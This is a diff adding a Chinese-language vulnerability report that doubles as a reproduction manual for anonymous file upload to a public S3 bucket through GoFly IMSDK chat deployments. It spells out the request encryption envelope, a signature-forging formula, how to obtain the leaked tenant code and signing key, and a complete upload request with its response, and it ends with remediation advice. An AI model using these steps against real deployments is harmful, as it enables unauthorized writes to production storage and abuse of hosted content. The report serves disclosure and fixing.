@@ -1,0 +1,79 @@
+# GoFly IMSDK /ansiox：零签名任意文件上传 → 公开 S3 桶
+
+> 合并来源：同 code 既有条目（原正文为空），本次补全为可复现手册。finding_id=644 / task#35。
+
+## 0｜前置与指纹
+- 目标为 GoFly IMSDK 系客服部署（前端 bundle 内）：`chatMark="/ansiox"`、`commonPreUrl="/v1/common"`、
+  `visitorPreUrl="/v1/visitor"`、`unSignApiArray=["/v1/server_time","/v1/common/img/upload","/v1/common/file/upload"]`。
+- 加密信封：`/key/v3/get` 匿名下发 P-256 JWK，可自建 ECDH 会话（与前端 EncryptionHandler 一致）。
+- 租户码 `x-t-id` = 前端配置 / flagd 泄露的 `goflyCode` / `telnetCode`（本例 <REDACTED>）；匿名即可取得。
+- 零账号 / 零 Cookie / 零 Authorization；UN_SIGN 路径不需要 `X-Nonce` / `X-Signature`。
+
+## 1｜/svc 信封格式（照抄要点）
+```
+URL : /svc/<base64url(AES-GCM(inner path))>
+      inner path = "/ansiox/v1/common/img/upload"
+Headers:
+  X-Key                : <ECDH 共享密钥标识>
+  X-Sign               : <信封签名>
+  X-Encrypt-Ver        : 3
+  X-Encrypt-Timestamp  : <ms>
+  X-Encrypt-Signature  : HMAC(inner|ts|iv)
+  X-Sdk-Version        : v2
+```
+- 带 `File/Blob` 的请求走前端 `hasFile` 分支：**只加密路径，body 明文 multipart，签名只覆盖路径**。
+- 不带文件的 JSON 接口：body 也要密文并 base64 文本发送，否则 `400 Body decryption failed`。
+- SIGN_TELNET 接口（如 `/v1/visitor/*`）：额外 `X-Nonce` / `X-Signature`，密钥 `md5(telnetCode)`，
+  公式 `md5(key + "k1=v1&k2=v2"(去空值,按 key 升序,有值才 k=v) + key)`，参数含 `appid=telnetCode`、`nonce_str`、
+  `time_stamp`（取 `/v1/server_time` 的 data）。命中后 `/v1/visitor/start` 会回吐 `enterpriseInfo.key`（SIGN_KEY），
+  随后 `send_chat_message` / `agent/scheduler` / `message_channel_sync` / `conversation_history` 全部可签名调用。
+
+## 2｜匿名上传
+```
+POST /svc/<b64url(AES-GCM("/ansiox/v1/common/img/upload"))>
+Host: <HOST>
+x-t-id: <TELNET_CODE>
+X-Timestamp: <ms>
+X-Sdk-Version: v2
+X-Key: ...  X-Sign: ...  X-Encrypt-Ver: 3  X-Encrypt-Timestamp: ...  X-Encrypt-Signature: ...
+Content-Type: multipart/form-data; boundary=----b
+
+------b
+Content-Disposition: form-data; name="file"; filename="a.png"
+Content-Type: image/png
+
+PROBE this is not an image at all
+------b--
+```
+响应（实测）：
+```json
+{"code":0,"data":{
+  "cover":"",
+  "img_path":"https://s3.ap-southeast-1.amazonaws.com/my-gofly-res/<tenantId>/20261119/<uuid>.png",
+  "object_key":"<tenantId>/20261119/<uuid>.png"}}
+```
+
+## 3｜判据（缺一不算）
+1. 200 + `code:0` + `img_path` 为 S3 直链；
+2. 零凭据 `curl -D - <img_path>` → 200，`Content-Type: image/<ext>`，body 与上传字节逐字一致（纯文本也照收 → 服务端不校验内容）；
+3. 阴性对照：不带 `x-t-id` → `400 {"code":1,"msg":"tenant not found"}`；伪造 `x-t-id: deadbeef` → `200 {"code":10006,"msg":"找不到企业信息"}`。
+
+## 4｜边界
+- 扩展名白名单 `png/jpg/jpeg/gif`（mp4 走 ffmpeg 转码），文件名被重命名为 `<uuid>`，**路径与后缀不可控**。
+- 前置 EdgeOne 会检查明文 multipart body，含 `<script>`/`<html>`/`onload=` → 403；`.html/.svg/.js/.php` 文件名直接 `10008`。
+  → 无法形成同源存储型 XSS / getshell，定性为「未授权写入生产对象存储 + 任意内容托管」。
+- `/v1/common/file/upload` 在该部署未注册（POST/GET/PUT 均 404）；该命名空间无 `file/get|info|list`。
+- S3 桶不可列举：`?list-type=2` → AccessDenied，只能回读自己上传的 URL。
+
+## 5｜失败排查
+- `tenant not found` / `10006`：缺 x-t-id 或租户码错。
+- `400 Body decryption failed`：把 multipart 按 JSON 加密发（或反之）。
+- `10001 签名参数为空`：`/v1/visitor/` 下**未注册**路径也会落到签名闸门，别据此判端点存在。
+- 应用 404 是 9 字节纯文本 `Not Found`；Caddy SPA 兜底是 `200 / 8060B HTML`，可区分。
+- 假 200/假 400：本机代理改写 multipart，加 `--noproxy '*'`。
+
+## 6｜修复建议
+- 把 `/v1/common/img/upload` 移出 UN_SIGN（强制登录或至少强制 SIGN_TELNET 签名）；
+- 服务端校验文件真实 MIME 与图片魔数，限制大小；
+- 租户码不得作为唯一信任根从公开端点泄露（flagd 配置外泄需轮换）；
+- 产物桶改为私有 + 预签名下载，禁止匿名直读。
